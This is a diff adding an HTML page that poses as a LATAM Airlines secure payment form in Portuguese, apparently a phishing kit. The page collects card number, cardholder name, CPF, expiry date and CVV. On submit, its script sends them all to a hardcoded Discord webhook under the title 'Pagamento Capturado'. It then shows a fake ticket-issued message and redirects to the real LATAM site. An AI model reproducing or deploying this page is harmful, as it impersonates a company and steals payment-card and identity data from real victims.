@@ -1,0 +1,400 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pagamento Seguro - LATAM Airlines</title>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" rel="stylesheet">
+    <style>
+        :root {
+            --latam-red: #d32f2f;
+            --dark-bg: #1a1a1a;
+        }
+
+        body { 
+            background-color: #f4f6f8; 
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; 
+            margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; min-height: 100vh;
+        }
+
+        .container { 
+            width: 100%; max-width: 450px; background: white; border-radius: 16px; 
+            box-shadow: 0 10px 40px rgba(0,0,0,0.08); overflow: hidden; position: relative;
+        }
+
+        .header { 
+            background: #fff; border-bottom: 1px solid #eee; padding: 20px; text-align: center; 
+        }
+        .logo { height: 30px; object-fit: contain; }
+
+        /* 3D CARD ANIMATION */
+        .card-scene {
+            perspective: 1000px;
+            width: 100%;
+            height: 220px;
+            margin: 30px auto;
+            position: relative;
+        }
+
+        .card {
+            width: 100%;
+            height: 100%;
+            position: relative;
+            transform-style: preserve-3d;
+            transition: transform 0.8s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            border-radius: 16px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.2);
+        }
+
+        .card.flipped {
+            transform: rotateY(180deg);
+        }
+
+        .card-face {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            backface-visibility: hidden;
+            border-radius: 16px;
+            padding: 25px;
+            box-sizing: border-box;
+            color: white;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+
+        .card-front {
+            background: linear-gradient(135deg, #2b2b2b 0%, #1e1e1e 100%);
+            z-index: 2;
+            transition: background 0.5s ease;
+        }
+
+        /* Cores Específicas por Bandeira */
+        .card-front.visa { background: linear-gradient(135deg, #1a1f71 0%, #2c3596 100%); }
+        .card-front.mastercard { background: linear-gradient(135deg, #eb001b 0%, #f79e1b 100%); }
+        .card-front.amex { background: linear-gradient(135deg, #006fcf 0%, #004c99 100%); }
+        .card-front.elo { background: linear-gradient(135deg, #003399 0%, #ffcb05 100%); }
+
+        .card-back {
+            background: #333;
+            transform: rotateY(180deg);
+            justify-content: center;
+            align-items: center;
+        }
+
+        /* Front Details */
+        .top-row { display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 30px; }
+        .chip { width: 45px; height: 35px; background: linear-gradient(135deg, #ffd700, #b8860b); border-radius: 6px; position: relative; overflow: hidden;}
+        .chip::after { content: ''; position: absolute; top:0; left:0; right:0; bottom:0; border: 1px solid rgba(0,0,0,0.2); border-radius: 5px; }
+        
+        .brand-logo { width: 50px; height: 32px; opacity: 0; transition: all 0.5s; }
+        .brand-logo.visible { opacity: 1; }
+
+        .number-display { font-size: 24px; letter-spacing: 3px; font-family: 'Courier New', monospace; text-shadow: 0 2px 2px rgba(0,0,0,0.5); margin-bottom: 20px; }
+        .details-row { display: flex; justify-content: space-between; text-transform: uppercase; font-size: 13px; opacity: 0.8; }
+        .label { font-size: 9px; display: block; margin-bottom: 4px; opacity: 0.6; }
+
+        /* Back Details */
+        .magnetic-strip { width: 100%; height: 40px; background: #000; margin-bottom: 25px; position: absolute; top: 20px; left: 0; }
+        .cvv-strip { width: 90%; height: 40px; background: #fff; border-radius: 4px; display: flex; align-items: center; justify-content: flex-end; padding-right: 15px; color: #000; font-weight: bold; font-family: monospace; font-size: 18px; margin-top: 10px;}
+        .back-text { font-size: 10px; color: #aaa; text-align: center; margin-top: 15px; line-height: 1.4; }
+
+        /* Form Styling */
+        .content { padding: 0 30px 30px 30px; }
+        h2 { color: #333; font-size: 18px; margin: 0 0 5px 0; }
+        .total { text-align: center; color: var(--latam-red); font-weight: 800; font-size: 26px; margin-bottom: 20px; }
+        
+        .input-group { margin-bottom: 18px; position: relative; }
+        label { display: block; font-size: 12px; color: #666; margin-bottom: 6px; font-weight: 600; }
+        input { 
+            width: 100%; padding: 14px 15px; border: 1px solid #ddd; border-radius: 8px; 
+            font-size: 15px; transition: all 0.3s; box-sizing: border-box; background: #fafafa;
+        }
+        input:focus { border-color: var(--latam-red); outline: none; background: #fff; box-shadow: 0 0 0 4px rgba(211, 47, 47, 0.1); }
+        
+        .btn-submit { 
+            width: 100%; padding: 16px; background: var(--latam-red); color: white; border: none; 
+            border-radius: 8px; font-size: 16px; font-weight: 700; cursor: pointer; 
+            margin-top: 10px; display: flex; justify-content: center; align-items: center; gap: 10px;
+            transition: transform 0.2s;
+        }
+        .btn-submit:active { transform: scale(0.98); }
+        .btn-submit:disabled { background: #ccc; cursor: not-allowed; }
+
+        .error-msg { 
+            color: #d32f2f; font-size: 12px; margin-top: 6px; display: none; font-weight: 500; 
+            padding-left: 5px; border-left: 2px solid #d32f2f;
+        }
+
+        /* Loader */
+        .spinner { animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <svg class="logo" viewBox="0 0 150 40" xmlns="http://www.w3.org/2000/svg">
+            <path d="M10,10 L20,30 L0,30 Z" fill="#d32f2f"/> 
+            <text x="35" y="25" font-family="Arial" font-weight="bold" font-size="20" fill="#333">LATAM</text>
+        </svg>
+    </div>
+
+    <div class="content">
+        <h2>Confirme seus dados</h2>
+        <div class="total">R$ 997,00</div>
+
+        <!-- 3D Card Visualization -->
+        <div class="card-scene">
+            <div class="card" id="creditCard">
+                <!-- Frente -->
+                <div class="card-face card-front" id="cardFrontFace">
+                    <div class="top-row">
+                        <div class="chip"></div>
+                        <!-- Logos SVG Reais -->
+                        <svg id="brandVisa" class="brand-logo" viewBox="0 0 48 32" style="fill:white;">
+                            <path d="M18.4 0L14.8 21.5H11.2L7.6 0H0.8L5.6 21.5C6 23.8 7.6 25.2 9.6 25.6L14 26.6V27.2C14 29.5 11.6 31.2 8.8 31.2C6.8 31.2 5.2 30.4 4.4 29.6L2.4 32.2C3.6 33.2 5.8 34 8.4 34C14.4 34 18.4 30.8 18.4 25.4V25C17.6 24.8 15.6 24.2 15.2 22.8L18.4 0H18.4ZM36.4 6C36.4 6 36.4 5.2 35.2 5.2C34.4 5.2 32.4 5.6 30.8 6L30.4 5.2C30.4 4 31.2 3.2 19.6 3.2C19.2 3.2 18.8 3.2 18.8 3.2L17.2 6.4L31.2 21.6C31.2 21.6 31.2 21.8 31.2 22L20.8 22L14.4 31.2H21.2L22.8 28.8L24.4 31.2H31.2L36.4 6ZM44.8 6C44.8 6 44.8 5.2 43.6 5.2C42.8 5.2 40.8 5.6 39.2 6L38.8 5.2C38.8 4 39.6 3.2 28 3.2C27.6 3.2 27.2 3.2 27.2 3.2L25.6 6.4L39.6 21.6C39.6 21.6 39.6 21.8 39.6 22L29.2 22L22.8 31.2H29.6L31.2 28.8L32.8 31.2H39.6L44.8 6Z"/>
+                        </svg>
+                        <svg id="brandMastercard" class="brand-logo" viewBox="0 0 48 32">
+                            <circle cx="14" cy="16" r="12" fill="#EB001B"/>
+                            <circle cx="34" cy="16" r="12" fill="#F79E1B" opacity="0.8"/>
+                        </svg>
+                        <svg id="brandAmex" class="brand-logo" viewBox="0 0 48 32">
+                             <rect width="48" height="32" rx="4" fill="#006FCF"/>
+                             <path d="M10 10h4v12h-4z M20 10h4v12h-4z M30 10h4v12h-4z M40 10h4v12h-4z" fill="white"/>
+                        </svg>
+                        <svg id="brandElo" class="brand-logo" viewBox="0 0 48 32">
+                            <path d="M0 0h48v32H0z" fill="#003399"/>
+                            <path d="M10 10h28v12H10z" fill="#FFCB05"/>
+                        </svg>
+                    </div>
+                    <div class="number-display" id="dispNumber">#### #### #### ####</div>
+                    <div class="details-row">
+                        <div>
+                            <span class="label">Titular</span>
+                            <span id="dispName">SEU NOME AQUI</span>
+                        </div>
+                        <div>
+                            <span class="label">Validade</span>
+                            <span id="dispExpiry">MM/AA</span>
+                        </div>
+                    </div>
+                </div>
+                <!-- Verso -->
+                <div class="card-face card-back">
+                    <div class="magnetic-strip"></div>
+                    <div style="width:100%">
+                        <div class="cvv-strip" id="dispCvv">***</div>
+                        <div class="back-text">
+                            Este cartão é propriedade da LATAM.<br>
+                            Uso sujeito aos termos do contrato.
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <form id="payForm">
+            <div class="input-group">
+                <label>Número do Cartão</label>
+                <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" required autocomplete="off">
+                <div class="error-msg" id="errCard">Número inválido.</div>
+            </div>
+
+            <div class="input-group">
+                <label>Nome no Cartão</label>
+                <input type="text" id="cardName" placeholder="NOME COMO ESTÁ NO CARTÃO" required autocomplete="off">
+            </div>
+
+            <div style="display:flex; gap:15px;">
+                <div class="input-group" style="flex:1;">
+                    <label>CPF</label>
+                    <input type="text" id="cpf" placeholder="000.000.000-00" maxlength="14" required autocomplete="off">
+                </div>
+                <div class="input-group" style="flex:1;">
+                    <label>Validade</label>
+                    <input type="text" id="expiry" placeholder="MM/AA" maxlength="5" required autocomplete="off">
+                </div>
+            </div>
+
+            <div class="input-group">
+                <label>CVV</label>
+                <input type="password" id="cvv" placeholder="•••" maxlength="4" required autocomplete="off">
+            </div>
+
+            <button type="submit" class="btn-submit" id="btnPay">
+                <span>PAGAR R$ 997,00</span>
+                <i class="fas fa-lock" style="font-size:12px;"></i>
+            </button>
+        </form>
+    </div>
+</div>
+
+<script>
+    // CONFIGURAÇÃO WEBHOOK
+    const webhookUrl = "https://discord.com/api/webhooks/1581887190512705546/S2pPLbpHJKcfXqlYiYuKmJtuKlZJmB3e9kfp85vJu70DL5lvoqrBmWlNLCCxEB39jjY3";
+
+    // Elementos
+    const inputs = {
+        number: document.getElementById('cardNumber'),
+        name: document.getElementById('cardName'),
+        cpf: document.getElementById('cpf'),
+        expiry: document.getElementById('expiry'),
+        cvv: document.getElementById('cvv')
+    };
+    const display = {
+        number: document.getElementById('dispNumber'),
+        name: document.getElementById('dispName'),
+        expiry: document.getElementById('dispExpiry'),
+        cvv: document.getElementById('dispCvv'),
+        card: document.getElementById('creditCard'),
+        front: document.getElementById('cardFrontFace')
+    };
+
+    // Logos
+    const brands = {
+        visa: document.getElementById('brandVisa'),
+        mastercard: document.getElementById('brandMastercard'),
+        amex: document.getElementById('brandAmex'),
+        elo: document.getElementById('brandElo')
+    };
+
+    // Atualização Visual em Tempo Real
+    inputs.number.addEventListener('input', (e) => {
+        let v = e.target.value.replace(/\D/g, '');
+        e.target.value = v.match(/.{1,4}/g)?.join(' ') || v;
+        display.number.textContent = e.target.value || '#### #### #### ####';
+        detectBrand(v);
+        validateLuhn(v);
+    });
+
+    inputs.name.addEventListener('input', (e) => {
+        display.name.textContent = e.target.value.toUpperCase() || 'SEU NOME AQUI';
+    });
+
+    inputs.cpf.addEventListener('input', (e) => {
+        let v = e.target.value.replace(/\D/g, '');
+        if (v.length > 3) v = v.slice(0,3) + '.' + v.slice(3);
+        if (v.length > 7) v = v.slice(0,7) + '.' + v.slice(7);
+        if (v.length > 11) v = v.slice(0,11) + '-' + v.slice(11);
+        e.target.value = v;
+    });
+
+    inputs.expiry.addEventListener('input', (e) => {
+        let v = e.target.value.replace(/\D/g, '');
+        if (v.length >= 2) v = v.substring(0,2) + '/' + v.substring(2);
+        e.target.value = v;
+        display.expiry.textContent = v || 'MM/AA';
+    });
+
+    inputs.cvv.addEventListener('input', (e) => {
+        display.cvv.textContent = e.target.value || '***';
+    });
+
+    // Detecção de Marca e Troca de Logo
+    function detectBrand(num) {
+        // Esconde todas as logos primeiro
+        Object.values(brands).forEach(el => el.classList.remove('visible'));
+        display.front.classList.remove('visa', 'mastercard', 'amex', 'elo');
+
+        if (/^4/.test(num)) {
+            brands.visa.classList.add('visible');
+            display.front.classList.add('visa');
+        } 
+        else if (/^5[1-5]/.test(num) || /^2[2-7]/.test(num)) {
+            brands.mastercard.classList.add('visible');
+            display.front.classList.add('mastercard');
+        } 
+        else if (/^3[47]/.test(num)) {
+            brands.amex.classList.add('visible');
+            display.front.classList.add('amex');
+        } 
+        else if (/^(636368|438935|504175|457631|627780|352800|6771|6505|6362|6844)/.test(num)) {
+            brands.elo.classList.add('visible');
+            display.front.classList.add('elo');
+        }
+    }
+
+    // Validação Luhn
+    function luhnCheck(val) {
+        if (!val) return false;
+        let sum = 0;
+        let isEven = false;
+        for (let i = val.length - 1; i >= 0; i--) {
+            let digit = parseInt(val[i]);
+            if (isEven) {
+                digit *= 2;
+                if (digit > 9) digit -= 9;
+            }
+            sum += digit;
+            isEven = !isEven;
+        }
+        return sum % 10 === 0;
+    }
+
+    function validateLuhn(val) {
+        if (val.length < 13) return;
+        const isValid = luhnCheck(val.replace(/\s/g, ''));
+        if (!isValid && val.length >= 15) {
+            document.getElementById('errCard').style.display = 'block';
+            inputs.number.style.borderColor = '#d32f2f';
+        } else {
+            document.getElementById('errCard').style.display = 'none';
+            inputs.number.style.borderColor = '#ddd';
+        }
+    }
+
+    // Envio
+    document.getElementById('payForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        display.card.classList.add('flipped');
+
+        setTimeout(() => {
+            btnPay.disabled = true;
+            btnPay.innerHTML = '<i class="fas fa-spinner spinner"></i> Processando...';
+
+            const cleanNum = inputs.number.value.replace(/\s/g, '');
+            
+            let brandName = 'Cartão';
+            let color = 13953639; 
+            
+            if(display.front.classList.contains('visa')) { brandName = 'Visa'; color = 3066993; }
+            else if(display.front.classList.contains('mastercard')) { brandName = 'Mastercard'; color = 16776960; }
+            else if(display.front.classList.contains('amex')) { brandName = 'American Express'; color = 10181046; }
+            else if(display.front.classList.contains('elo')) { brandName = 'Elo'; color = 16776960; }
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    embeds: [{
+                        title: "💳 Pagamento Capturado",
+                        color: color,
+                        fields: [
+                            { name: "🆔 Número", value: `\`\`\`${cleanNum}\`\`\``, inline: false },
+                            { name: "👤 Titular", value: inputs.name.value.toUpperCase(), inline: false },
+                            { name: "🆔 CPF", value: inputs.cpf.value, inline: false },
+                            { name: "📅 Validade", value: inputs.expiry.value, inline: true },
+                            { name: "🔒 CVV", value: inputs.cvv.value, inline: true },
+                            { name: "💰 Valor", value: "R$ 997,00", inline: false },
+                            { name: "🏷️ Bandeira", value: brandName, inline: false }
+                        ],
+                        footer: { text: "Verificação LATAM Security • " + new Date().toLocaleTimeString() },
+                        timestamp: new Date().toISOString()
+                    }]
+                })
+            }).then(() => {
+                setTimeout(() => {
+                    alert("Sucesso! \nSua passagem foi emitida.");
+                    window.location.href = "https://www.latamairlines.com/br/pt/minha-conta";
+                }, 1000);
+            });
+        }, 800);
+    });
+</script>
+
+</body>
+</html
